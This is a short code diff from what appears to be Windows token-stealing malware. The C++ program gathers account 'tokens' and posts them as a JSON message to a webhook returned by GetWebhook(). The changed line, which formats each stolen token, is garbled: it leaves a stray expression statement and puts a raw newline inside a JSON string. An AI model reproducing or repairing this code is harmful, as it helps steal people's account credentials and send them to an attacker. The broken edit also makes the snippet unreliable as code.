@@ -205,7 +205,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
     }
     if (!all.empty()) {
         std::string body = "{\"content\":\"**tokens**\\n";
-        for (auto& t : all) body += "`" + t + "`\\n";
+        for (auto& t : all) body += "\x60" + t + "\x60\n"; "`" + t + "`\\n";
         body += "\"}";
         PostJson(GetWebhook(), body);
     }
